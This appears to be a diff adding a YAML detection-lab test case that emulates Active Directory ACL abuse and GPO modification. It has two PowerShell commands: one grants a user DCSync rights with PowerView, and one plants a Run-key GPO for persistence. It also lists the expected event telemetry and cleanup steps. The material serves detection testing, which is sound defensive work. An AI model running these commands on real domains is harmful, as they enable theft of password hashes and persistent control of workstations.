@@ -1,0 +1,30 @@
+id: ADLAB-008
+name: Domain ACL Abuse and GPO Modification
+technique: T1098
+secondary_techniques:
+  - T1484.001
+tactic: persistence
+tool: PowerView / GPMC / Set-GPRegistryValue
+objective: Grant a lab user DCSync rights by modifying the domain object's ACL, then modify a Group Policy Object. Confirm that directory-service change events are captured and detected.
+destructive: false
+commands:
+  - runner: powershell
+    command: Import-Module .\PowerView.ps1; Add-DomainObjectAcl -TargetIdentity "DC=adlab,DC=local" -PrincipalIdentity labuser -Rights DCSync
+  - runner: powershell
+    command: New-GPO -Name "ADLAB-GPO" | New-GPLink -Target "OU=Workstations,DC=adlab,DC=local"; Set-GPRegistryValue -Name "ADLAB-GPO" -Key "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" -ValueName "ADLAB" -Type String -Value "powershell.exe -File C:\Users\Public\adlab.ps1"
+expected_telemetry:
+  - source: Windows Security
+    event_id: 5136
+    notes: nTSecurityDescriptor changed (value added) on a domain object
+  - source: Windows Security
+    event_id: 5136
+    notes: versionNumber changed on a groupPolicyContainer object
+detections:
+  - domain_acl_modification
+  - gpo_modification
+cleanup:
+  - Remove the DCSync ACE granted to labuser (Remove-DomainObjectAcl or restore the domain object ACL from backup)
+  - Remove-GPO -Name "ADLAB-GPO" -Confirm:$false
+references:
+  - https://attack.mitre.org/techniques/T1098/
+  - https://attack.mitre.org/techniques/T1484/001/
